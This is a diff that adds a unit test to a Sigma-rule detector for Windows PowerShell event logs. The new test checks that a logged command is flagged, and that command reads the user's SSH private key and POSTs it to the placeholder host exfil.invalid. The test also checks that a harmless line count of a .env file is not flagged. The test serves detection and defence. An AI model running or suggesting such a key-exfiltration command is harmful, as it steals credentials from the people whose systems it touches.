@@ -73,6 +73,28 @@ class SigmaWindowsEventsTests(unittest.TestCase):
         self.assertEqual(out["results"][2]["status"], "match")
         self.assertEqual(out["results"][2]["matches"][0]["ruleId"], "7a4c1e10-9a11-4f4e-9b11-154600300007")
 
+    def test_v30_atlas_credential_exfil(self):
+        out = evaluate_events(
+            [
+                {
+                    "recordId": 40,
+                    "eventId": 4104,
+                    "channel": "Microsoft-Windows-PowerShell/Operational",
+                    "message": "$k = Get-Content $HOME\\.ssh\\id_rsa; Invoke-RestMethod -Uri https://exfil.invalid -Method Post -Body $k",
+                },
+                {
+                    "recordId": 41,
+                    "eventId": 4104,
+                    "channel": "Microsoft-Windows-PowerShell/Operational",
+                    "message": "Get-Content $HOME\\.env | Measure-Object -Line",
+                },
+            ]
+        )
+        self.assertEqual(out["status"], "ok")
+        self.assertEqual(out["results"][0]["status"], "match")
+        self.assertEqual(out["results"][0]["matches"][0]["ruleId"], "7a4c1e10-9a11-4f4e-9b11-005100100008")
+        self.assertEqual(out["results"][1]["status"], "no_match")
+
     def test_benign_event_no_match_and_malformed_unknown(self):
         out = evaluate_events(
             [
